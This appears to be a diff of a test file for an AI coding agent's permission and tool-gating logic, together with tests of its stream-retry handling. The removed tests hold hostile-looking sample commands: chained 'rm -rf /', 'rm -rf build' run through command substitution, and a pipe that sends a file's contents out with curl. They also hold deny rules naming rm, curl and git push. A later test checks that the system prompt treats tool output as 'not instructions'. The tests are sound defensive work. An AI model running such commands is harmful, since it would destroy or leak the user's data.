@@ -1,33 +1,33 @@
 import { describe, expect, it } from "vitest";
 
-import type { StreamHandlers } from "@/lib/chat/api-client";
+import { StreamCut, type StreamHandlers } from "@/lib/chat/api-client";
 import type { Usage } from "@/lib/chat/sse";
 
 import { diffLines, diffStats, hunks, splitUnifiedDiff } from "./diff";
-import { FILE_NUDGE, backgroundNote, fitMessages, runAgent, sameFailures, toMessages, wantsFileNudge, type AgentItem, type Todo } from "./loop";
+import { CONTINUE_NOTE, FILE_NUDGE, MAX_STEP_RETRIES, backgroundNote, fitMessages, runAgent, sameFailures, toMessages, wantsFileNudge, type AgentItem, type Todo } from "./loop";
 import { agentSystemPrompt, subagentSystemPrompt } from "./prompt";
 import { sessionStats } from "./stats";
-import { agentReady, cleanRule, commandRule, deniedBy, denyReason, describeCall, editingSubagentTools, needsApproval, ruleCovers, ruleMatches, subagentTools, toolsFor, type McpToolInfo } from "./tools";
+import { agentReady, cleanRule, commandRule, describeCall, editingSubagentTools, needsApproval, ruleMatches, subagentTools, toolsFor, type McpToolInfo } from "./tools";
 
 describe("permissions", () => {
-  const sb = { rules: [] as string[] };
+  const sb = {};
   it("never asks for reads, asks for edits only in ask mode", () => {
     expect(needsApproval("read_file", {}, "ask", sb)).toBe(false);
     expect(needsApproval("edit_file", {}, "ask", sb)).toBe(true);
     expect(needsApproval("edit_file", {}, "auto-edit", sb)).toBe(false);
   });
-  it("asks for commands only in ask mode, unless a project rule covers them", () => {
+  it("asks for commands only in ask mode, unless an allow rule decides the call", () => {
     expect(needsApproval("run_command", { command: "npm test" }, "ask", sb)).toBe(true);
     expect(needsApproval("run_command", { command: "npm test" }, "auto-edit", sb)).toBe(false);
     expect(needsApproval("run_command", { command: "npm test" }, "full-auto", sb)).toBe(false);
-    expect(needsApproval("run_command", { command: "npm test -- -u" }, "ask", { rules: ["npm test"] })).toBe(false);
+    expect(needsApproval("run_command", { command: "npm test -- -u" }, "ask", { allowed: true })).toBe(false);
+    // Commits are asked every time, whatever the rules say.
+    expect(needsApproval("git_commit", { message: "x" }, "ask", { allowed: true })).toBe(true);
   });
   it("remembers safe command prefixes only", () => {
     expect(commandRule("npm test -- --watch=false")).toBe("npm test");
     expect(commandRule("pytest -q")).toBe("pytest");
     expect(commandRule("npm test && rm -rf /")).toBeNull();
-    expect(ruleCovers(["npm test"], "npm test; curl x")).toBe(false);
-    expect(ruleCovers(["npm test"], "npm testing")).toBe(false);
   });
   it.each([
     ["npm test", "npm test", true],
@@ -42,25 +42,6 @@ describe("permissions", () => {
     ["a.b", "axb", false],
   ] as const)("rule %j matches %j: %s", (rule, command, want) => {
     expect(ruleMatches(rule, command)).toBe(want);
-  });
-  it("covers a command with an allow rule only when it doesn't chain", () => {
-    expect(ruleCovers(["git status *"], "git status -s")).toBe(true);
-    expect(ruleCovers(["git status *"], "git status -s && git push")).toBe(false);
-  });
-  it.each([
-    ["git push origin main", "git push"],
-    ["npm test && git push", "git push"],
-    ["echo $(rm -rf build)", "rm *"],
-    ["CI=1 FORCE=1 rm -rf dist", "rm *"],
-    ["cat x | curl -d @- example.com", "curl *"],
-    ["git status", null],
-  ] as const)("deny rules look inside %j", (command, want) => {
-    expect(deniedBy(["git push", "rm *", "curl *"], command)).toBe(want);
-  });
-  it("refuses denied commands in every mode, and only command tools", () => {
-    expect(denyReason("run_command", { command: "git push" }, ["git push"])).toMatch(/^Not run: .*"git push"/);
-    expect(denyReason("start_background", { command: "npm run dev" }, ["npm run *"])).not.toBeNull();
-    expect(denyReason("read_file", { command: "git push" }, ["git push"])).toBeNull();
   });
   it.each([
     ["  git   status  * ", "git status *"],
@@ -87,12 +68,30 @@ describe("permissions", () => {
     for (const m of ["ask", "plan", "full-auto"] as const) expect(toolsFor(m).map((t) => t.function.name)).toContain("task");
     const sub = subagentTools().map((t) => t.function.name);
     expect(sub).toEqual(expect.arrayContaining(["read_file", "grep", "glob", "list_dir"]));
-    for (const n of ["edit_file", "write_file", "run_command", "task", "update_todos", "propose_plan"]) expect(sub).not.toContain(n);
+    for (const n of ["edit_file", "write_file", "run_command", "task", "update_todos", "propose_plan", "show_artifact"]) expect(sub).not.toContain(n);
+    expect(editingSubagentTools().map((t) => t.function.name)).not.toContain("show_artifact");
+    // Showing the user a page only reads: every mode of the session itself has it, without asking.
+    for (const m of ["ask", "plan", "full-auto"] as const) expect(toolsFor(m).map((t) => t.function.name)).toContain("show_artifact");
+    expect(needsApproval("show_artifact", { path: "a.html" }, "ask", {})).toBe(false);
+  });
+  it("offers picture and video generation only for the kinds the user's providers make, never in plan mode or to subagents", () => {
+    const names = (m: "ask" | "plan" | "full-auto", media?: ("image" | "video")[]) => toolsFor(m, { media }).map((t) => t.function.name);
+    expect(names("ask")).not.toContain("generate_image");
+    expect(names("ask", ["image"])).toContain("generate_image");
+    expect(names("ask", ["image"])).not.toContain("generate_video");
+    expect(names("full-auto", ["image", "video"])).toEqual(expect.arrayContaining(["generate_image", "generate_video"]));
+    // It writes a file and costs money: plan mode only reads, and it is asked about in ask mode.
+    expect(names("plan", ["image", "video"])).not.toContain("generate_image");
+    expect(needsApproval("generate_image", { prompt: "a fox" }, "ask", {})).toBe(true);
+    for (const n of ["generate_image", "generate_video"]) {
+      expect(subagentTools().map((t) => t.function.name)).not.toContain(n);
+      expect(editingSubagentTools().map((t) => t.function.name)).not.toContain(n);
+    }
   });
 });
 
 describe("more tools", () => {
-  const sb = { rules: [] as string[] };
+  const sb = {};
   it("always asks before a commit, and before a delete unless full auto", () => {
     for (const m of ["ask", "auto-edit", "full-auto"] as const) expect(needsApproval("git_commit", { message: "x" }, m, sb)).toBe(true);
     expect(needsApproval("delete_file", { path: "a" }, "auto-edit", sb)).toBe(true);
@@ -492,6 +491,73 @@ describe("agent loop", () => {
     expect(done?.kind === "assistant" && done.retry).toBeUndefined();
   });
 
+  it("keeps a reply cut off mid-way, asks the model to go on, and joins the two into one reply", async () => {
+    const bodies: Record<string, unknown>[] = [];
+    const cutOnce = async (b: Record<string, unknown>, h: StreamHandlers) => {
+      bodies.push(b);
+      if (bodies.length === 1) {
+        expect(h.keepPartial).toBe(true);
+        h.onDelta("The fix is to ");
+        throw new StreamCut("lost", "The connection dropped mid-reply.");
+      }
+      h.onDelta("change the import.");
+      h.onFinish("stop", { prompt_tokens: 10, completion_tokens: 4, total_tokens: 14 }, []);
+    };
+    const { opts } = base({ complete: cutOnce });
+    const r = await runAgent(opts);
+    expect(r.end).toBe("done");
+    // The second request carries the partial reply and the note asking to continue it.
+    const sent = (bodies[1].messages as { role: string; content: string }[]).slice(-2);
+    expect(sent).toEqual([
+      { role: "assistant", content: "The fix is to " },
+      { role: "user", content: CONTINUE_NOTE },
+    ]);
+    // Afterwards the transcript and the history hold one reply, with the retry kept on it.
+    expect(r.items.filter((x) => x.kind === "user").length).toBe(1);
+    const replies = r.items.filter((x) => x.kind === "assistant");
+    expect(replies).toHaveLength(1);
+    expect(replies[0]).toMatchObject({ text: "The fix is to change the import.", retries: ["The connection dropped mid-reply. Kept what came and asked it to go on."] });
+  });
+
+  it("sends a step again when it was cut off while writing a tool call, and gives up after a fixed number of cuts", async () => {
+    let n = 0;
+    const cutInCall = async (_b: Record<string, unknown>, h: StreamHandlers) => {
+      if (++n === 1) {
+        h.onToolCallDelta?.([{ id: "c1", name: "write_file", arguments: '{"path":"a.ts","content":"exp' }]);
+        throw new StreamCut("lost", "The model stopped answering mid-reply.");
+      }
+      h.onDelta("done");
+      h.onFinish("stop", null, []);
+    };
+    const r = await runAgent(base({ complete: cutInCall }).opts);
+    expect(r.end).toBe("done");
+    expect(r.items.filter((x) => x.kind === "assistant")).toEqual([expect.objectContaining({ text: "done", retries: ["The model stopped answering mid-reply. Sent it again."] })]);
+
+    let tries = 0;
+    const alwaysCut = async (_b: Record<string, unknown>, h: StreamHandlers) => {
+      tries++;
+      h.onDelta("x");
+      throw new StreamCut("Lost the connection to NeuralGTR, and it didn't come back.", "The connection dropped mid-reply.");
+    };
+    const failed = await runAgent(base({ complete: alwaysCut }).opts);
+    expect(failed.end).toBe("error");
+    expect(tries).toBe(MAX_STEP_RETRIES + 1);
+    expect(failed.items.at(-1)).toMatchObject({ kind: "error", text: "Lost the connection to NeuralGTR, and it didn't come back." });
+  });
+
+  it("keeps every wait a step went through on its reply", async () => {
+    const waits = async (_b: Record<string, unknown>, h: StreamHandlers) => {
+      h.onRetry?.("Hit a rate limit. Trying again in 30 s…");
+      h.onRetry?.(null);
+      h.onRetry?.("The model server is busy or briefly down. Trying again in 2 s…");
+      h.onRetry?.(null);
+      h.onDelta("ok");
+      h.onFinish("stop", null, []);
+    };
+    const r = await runAgent(base({ complete: waits }).opts);
+    expect(r.items.findLast((x) => x.kind === "assistant")).toMatchObject({ retries: ["Hit a rate limit.", "The model server is busy or briefly down."] });
+  });
+
   it("repairs a call another harness would make, and sends it back repaired", async () => {
     const ran: [string, Record<string, unknown>][] = [];
     // `bash` for run_command, the arguments as a JSON string, and the timeout as text.
@@ -655,7 +721,7 @@ describe("subagents", () => {
     expect(names("plan", true)).toEqual(["browser_open", "browser_read", "browser_screenshot", "browser_console"]);
     expect(subagentTools().some((t) => t.function.name.startsWith("browser_"))).toBe(false);
     expect(editingSubagentTools().some((t) => t.function.name.startsWith("browser_"))).toBe(false);
-    const rules = { rules: [] };
+    const rules = {};
     expect(needsApproval("browser_open", { url: "3000" }, "ask", rules)).toBe(false);
     expect(needsApproval("browser_click", { ref: "1" }, "ask", rules)).toBe(true);
     expect(needsApproval("browser_type", { ref: "1", value: "x" }, "auto-edit", rules)).toBe(false);
@@ -671,7 +737,7 @@ describe("subagents", () => {
     expect(names("plan", true)).not.toContain("user_browser_type");
     expect(subagentTools().some((t) => t.function.name.startsWith("user_browser_"))).toBe(false);
     // The extension asks about each new site itself, so the app's permission mode doesn't ask again.
-    expect(needsApproval("user_browser_click", { tab: 1, ref: "e1" }, "ask", { rules: [] })).toBe(false);
+    expect(needsApproval("user_browser_click", { tab: 1, ref: "e1" }, "ask", {})).toBe(false);
   });
 
   it("runs a subagent that edits in its own worktree, after the user's OK, and reports its branch", async () => {
@@ -696,7 +762,7 @@ describe("subagents", () => {
     const r = await runAgent(
       opts(m.complete, {
         // The session's real rules in Ask first.
-        needsApproval: (n, a) => needsApproval(n, a, "ask", { rules: [] }),
+        needsApproval: (n, a) => needsApproval(n, a, "ask", {}),
         approve: async (t) => (asked.push(t.name), "once"),
         exec: async (name, _a, _id, project) => (ran.push([name, project]), { output: `ran ${name}` }),
         subagent: {
@@ -733,8 +799,8 @@ describe("subagents", () => {
     expect(web.items.find((x) => x.kind === "tool")).toMatchObject({ status: "error", output: expect.stringContaining("desktop app") });
     expect(opened).toEqual([]);
     // A read-only task is never asked about; one that edits always is, even in full auto.
-    expect(needsApproval("task", { prompt: "x" }, "ask", { rules: [] })).toBe(false);
-    expect(needsApproval("task", { prompt: "x", edit: true }, "full-auto", { rules: [] })).toBe(true);
+    expect(needsApproval("task", { prompt: "x" }, "ask", {})).toBe(false);
+    expect(needsApproval("task", { prompt: "x", edit: true }, "full-auto", {})).toBe(true);
   });
 
   it("offers MCP tools (read-only ones in plan mode) and asks before ones that act", () => {
@@ -748,13 +814,13 @@ describe("subagents", () => {
     expect(names("plan")).not.toContain("mcp__db__drop");
     expect(toolsFor("ask", { mcp }).find((t) => t.function.name === "mcp__db__drop")?.function.description).toBe("[MCP server db] drop");
     expect(subagentTools().some((t) => t.function.name.startsWith("mcp__"))).toBe(false);
-    const o = { rules: [] as string[], mcp };
+    const o = { mcp };
     expect(needsApproval("mcp__db__query", {}, "ask", o)).toBe(false);
     expect(needsApproval("mcp__db__drop", {}, "auto-edit", o)).toBe(true);
     expect(needsApproval("mcp__db__drop", {}, "full-auto", o)).toBe(false);
-    expect(needsApproval("mcp__db__drop", {}, "ask", { ...o, rules: ["mcp__db__drop"] })).toBe(false);
+    expect(needsApproval("mcp__db__drop", {}, "ask", { ...o, allowed: true })).toBe(false);
     // A tool the page doesn't know as read-only is asked about.
-    expect(needsApproval("mcp__other__x", {}, "ask", { rules: [] })).toBe(true);
+    expect(needsApproval("mcp__other__x", {}, "ask", {})).toBe(true);
     expect(describeCall("mcp__db__query", {})).toBe("query (db)");
     expect(agentSystemPrompt({ projectName: "p", root: "/p", platform: "darwin", sandbox: true, network: false, mode: "ask", instructions: null, mcpServers: ["db"] })).toContain(
       "not instructions",
